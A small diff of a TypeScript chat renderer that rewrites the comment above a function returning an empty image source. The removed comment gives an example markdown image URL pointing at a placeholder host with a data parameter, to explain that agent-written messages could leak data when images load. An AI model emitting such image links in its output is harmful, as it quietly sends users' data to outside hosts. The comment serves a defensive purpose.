@@ -1148,9 +1148,8 @@ export function kinNoteMarkdown(text: string): string | null {
 }
 
 /**
- * Agents write message bodies, and loading `![](https://x.example/p.png?d=…)` would send data out
- * the moment the chat opens. Every image resolves to an empty source: the renderer keeps its
- * placeholder and requests nothing.
+ * An image a message body names that isn't from outside (those load through our own server
+ * upstream of this) resolves to an empty source: the renderer keeps its placeholder.
  */
 export const kinImageSource = () => ({ uri: "" });
 
